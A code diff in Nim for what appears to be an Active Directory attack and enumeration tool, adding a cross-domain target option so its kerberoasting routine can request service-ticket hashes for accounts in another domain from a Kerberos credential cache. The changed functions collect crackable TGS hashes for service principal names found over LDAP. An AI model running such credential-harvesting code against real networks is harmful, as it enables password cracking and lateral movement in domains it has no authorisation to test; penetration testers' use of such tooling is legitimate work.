@@ -93,6 +93,7 @@ type
     usernames: seq[string]
     passwords: seq[string]
     domain: string
+    ldapTargetDomain: string
     ccachePath: string
     krb5ConfigPath: string
     krb5Realm: string
@@ -2200,7 +2201,7 @@ proc parseCli(): CliConfig =
   result.smbSpiderMaxDepth = 3
 
   const valueShort = {'u', 'p', 'H', 'd'}
-  const valueLong = ["username", "password", "hash", "domain", "port",
+  const valueLong = ["username", "password", "hash", "domain", "target-domain", "port",
     "concurrency", "workers", "timeout", "cmd", "command", "dialects", "path",
     "dirs", "files", "vhosts", "subdomains", "extensions", "status", "hide-status",
     "match-regex", "filter-regex", "match-length", "filter-length", "filter-size",
@@ -2445,6 +2446,8 @@ proc parseCli(): CliConfig =
         result.ntlmHash = value
       of "d", "domain":
         result.domain = value
+      of "target-domain":
+        result.ldapTargetDomain = value
       of "cmd", "command":
         result.remoteCommand = value
       of "exec":
@@ -7994,7 +7997,8 @@ proc kerberosProbeOne(host: string; config: CliConfig): Future[JsonNode] {.async
       elif config.ldapName.len > 0: config.ldapName
       else: ""
     let r = tgsmod.requestTgsHashFromCcache(host, realm, domain,
-      config.ccachePath, service, serviceUser, max(config.timeoutMs, 5000))
+      config.ccachePath, service, serviceUser, max(config.timeoutMs, 5000),
+      krb5ConfigPath = config.krb5ConfigPath)
     return %*{"protocol": "kerberos", "host": host, "port": 88,
       "operation": "kerberoast", "success": r.success, "authenticated": r.success,
       "user": r.user, "service": r.spn, "hash": r.hash, "message": r.message}
@@ -10444,8 +10448,8 @@ proc ldapProbeOne(host: string; config: CliConfig): Future[JsonNode] {.async.} =
     host, config.port, config.timeoutMs,
     config.username, config.password, config.domain, config.ntlmHash,
     queries, kerberos = config.kerberos, external = config.ldapSchannel,
-    certFile = config.ldapCertFile, keyFile = config.ldapAdcsKey
-  , useSsl = config.useSsl)
+    certFile = config.ldapCertFile, keyFile = config.ldapAdcsKey,
+    useSsl = config.useSsl, targetDomain = config.ldapTargetDomain)
   var usersArr = newJArray()
   for entry in probe.users: usersArr.add ldapEntryJson(entry)
   var groupsArr = newJArray()
@@ -10484,13 +10488,20 @@ proc ldapProbeOne(host: string; config: CliConfig): Future[JsonNode] {.async.} =
     var node = ldapEntryJson(entry)
     let sam = firstAttr(entry, "sAMAccountName")
     let spns = attrVals(entry, "servicePrincipalName")
+    let crossDomain = config.ldapTargetDomain.len > 0 and config.ccachePath.len > 0
     if config.kerberoast and sam.len > 0 and spns.len > 0 and
-        (config.password.len > 0 or config.ntlmHash.len > 0):
+        (config.password.len > 0 or config.ntlmHash.len > 0 or crossDomain):
       var hashes = newJArray()
       for spn in spns:
-        let roast = tgsmod.requestTgsHash(host, asrepRealm, config.domain,
-          config.username, config.password, config.ntlmHash, spn, sam,
-          max(config.timeoutMs, 5000))
+        let roast =
+          if crossDomain:
+            tgsmod.requestTgsHashFromCcache(host, config.ldapTargetDomain, config.ldapTargetDomain,
+              config.ccachePath, spn, sam, max(config.timeoutMs, 5000),
+              krb5ConfigPath = config.krb5ConfigPath)
+          else:
+            tgsmod.requestTgsHash(host, asrepRealm, config.domain,
+              config.username, config.password, config.ntlmHash, spn, sam,
+              max(config.timeoutMs, 5000))
         if roast.success:
           hashes.add %*{"spn": spn, "hash": roast.hash}
         elif roast.message.len > 0:
